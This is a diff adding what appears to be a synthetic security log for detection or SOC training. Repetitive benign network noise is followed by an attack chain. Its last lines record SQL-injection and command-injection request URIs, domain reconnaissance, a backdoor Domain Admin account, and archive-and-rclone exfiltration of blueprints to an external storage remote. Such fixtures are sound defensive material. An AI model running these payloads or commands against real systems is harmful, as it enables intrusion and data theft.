@@ -1,0 +1,146 @@
+2026-12-13T06:00:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:00:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:00:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.1 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:01:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:01:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:01:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.2 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:02:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:02:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:02:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.3 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:03:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:03:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:03:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.4 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:04:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:04:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:04:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.5 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:05:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:05:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:05:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.6 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:06:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:06:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:06:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.7 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:07:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:07:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:07:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.8 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:08:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:08:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:08:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.9 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:09:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:09:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:09:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.10 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:10:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:10:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:10:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.11 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:11:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:11:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:11:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.12 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:12:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:12:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:12:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.13 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:13:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:13:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:13:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.14 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:14:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:14:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:14:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.15 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:15:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:15:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:15:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.16 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:16:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:16:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:16:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.17 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:17:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:17:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:17:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.18 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:18:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:18:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:18:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.19 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:19:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:19:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:19:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.20 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:20:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:20:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:20:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.21 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:21:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:21:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:21:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.22 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:22:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:22:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:22:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.23 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:23:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:23:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:23:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.24 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:24:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:24:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:24:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.25 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:25:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:25:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:25:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.26 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:26:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:26:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:26:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.27 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:27:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:27:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:27:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.28 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:28:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:28:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:28:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.29 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:29:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:29:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:29:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.30 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:30:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:30:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:30:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.31 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:31:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:31:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:31:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.32 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:32:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:32:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:32:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.33 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:33:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:33:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:33:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.34 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:34:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:34:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:34:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.35 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:35:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:35:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:35:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.36 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:36:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:36:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:36:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.37 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:37:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:37:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:37:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.38 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:38:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:38:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:38:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.39 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:39:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:39:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:39:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.40 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:40:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:40:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:40:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.41 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:41:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:41:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:41:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.42 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:42:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:42:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:42:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.43 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:43:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:43:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:43:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.44 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T06:44:07Z core-gw01 chronyd[412]: Selected source 193.104.22.1
+{"TimeCreated":"2026-12-13T06:44:21Z","Computer":"DC01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","QueryName":"login.microsoft.com"}
+2026-12-13T06:44:44Z fw-edge01 kernel: DROP IN=eth0 SRC=203.0.113.45 DST=10.10.2.20 PROTO=TCP DPT=8080
+2026-12-13T07:01:05Z waf-01 nginx: action=ALERT src_ip=45.141.87.19 dst_ip=10.10.2.20 dst_port=443 uri=/api/solar/inverters?plant=1+UNION+SELECT+username,password_hash+FROM+svc_accounts status=200
+2026-12-13T07:01:28Z waf-01 nginx: action=ALERT src_ip=45.141.87.19 dst_ip=10.10.2.20 dst_port=443 uri=/api/solar/export?cmd=whoami;id&webshell=1 status=200
+{"TimeCreated":"2026-12-13T07:02:14Z","Computer":"APP-PORTAL01.kness.local","EventID":4624,"LogonType":3,"TargetUserName":"svc_portal","IpAddress":"45.141.87.19","DestinationIp":"10.10.2.20"}
+{"TimeCreated":"2026-12-13T07:03:02Z","Computer":"APP-PORTAL01.kness.local","EventID":4688,"SubjectUserName":"svc_portal","NewProcessName":"C:\\Windows\\System32\\nltest.exe","CommandLine":"nltest.exe /dclist:kness.local"}
+{"TimeCreated":"2026-12-13T07:04:19Z","Computer":"DC01.kness.local","EventID":4769,"TargetUserName":"svc_portal","IpAddress":"10.10.2.20","TicketEncryptionType":"0x17","ServiceName":"mssql_erp_prod"}
+{"TimeCreated":"2026-12-13T07:05:45Z","Computer":"DC01.kness.local","EventID":4720,"SubjectUserName":"svc_portal","TargetUserName":"svc_portal","Message":" Rogue backdoor account adm_diag_temp created by svc_portal"}
+{"TimeCreated":"2026-12-13T07:06:10Z","Computer":"DC01.kness.local","EventID":4732,"SubjectUserName":"svc_portal","Message":"Account adm_diag_temp added to Domain Admins"}
+{"TimeCreated":"2026-12-13T07:07:33Z","Computer":"FS-ENG01.kness.local","EventID":4688,"SubjectUserName":"svc_portal","NewProcessName":"C:\\Program Files\\7-Zip\\7z.exe","CommandLine":"7z.exe a -pSecret2026 C:\\ProgramData\\kness_solar_projects_2026.7z D:\\Engineering\\SolarPV_Blueprints"}
+{"TimeCreated":"2026-12-13T07:08:20Z","Computer":"FS-ENG01.kness.local","EventID":22,"Provider":"Microsoft-Windows-Sysmon","User":"svc_portal","QueryName":"c2-exfil-chunk99a8f1b2.dnscat-tunnel.org"}
+{"TimeCreated":"2026-12-13T07:09:05Z","Computer":"FS-ENG01.kness.local","EventID":4688,"SubjectUserName":"svc_portal","NewProcessName":"C:\\Users\\Public\\rclone.exe","CommandLine":"rclone.exe copy C:\\ProgramData\\kness_solar_projects_2026.7z mega_ext:leak_bucket"}
+2026-12-13T07:09:40Z fw-edge01 CEF:0|KNESS|NextGenFW|2.4|9004|Large Outbound Data Exfiltration|9|src=10.10.2.20 dst=45.141.87.19 dpt=443 suser=svc_portal act=ALERT out=89450000 msg=data_transfer_anomaly_exfil
